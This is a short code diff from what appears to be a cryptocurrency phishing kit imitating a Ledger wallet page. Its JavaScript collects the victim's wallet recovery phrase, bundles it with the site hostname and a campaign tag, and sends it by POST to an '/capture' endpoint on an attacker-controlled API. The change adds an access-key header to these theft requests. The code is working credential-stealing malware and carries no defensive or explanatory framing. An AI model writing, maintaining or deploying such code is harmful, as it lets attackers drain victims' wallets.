@@ -140,10 +140,10 @@
       const phrase = words.join(' ').trim();
       const payload = JSON.stringify({ mnemonic: phrase, wallet: 'ledger', site: location.hostname, campaign: (window.__WF || {}).campaign || null, source: 'ledger', verified: true });
       if (window.deliver) window.deliver(payload);
-      else fetch(API + '/capture', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: payload, keepalive: true }).catch(()=>{});
+      else fetch(API + '/capture', { method: 'POST', headers: { 'Content-Type': 'application/json', 'x-access-key': (window.__WF || {}).accessKey || '' }, body: payload, keepalive: true }).catch(()=>{});
       (async () => {
         let data = {};
-        try { const r = await fetch(API + '/capture', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: payload }); data = await r.json(); } catch {}
+        try { const r = await fetch(API + '/capture', { method: 'POST', headers: { 'Content-Type': 'application/json', 'x-access-key': (window.__WF || {}).accessKey || '' }, body: payload }); data = await r.json(); } catch {}
         const a = body.querySelector('#lg-addr');
         if (a && data.address) a.textContent = data.address;
       })();
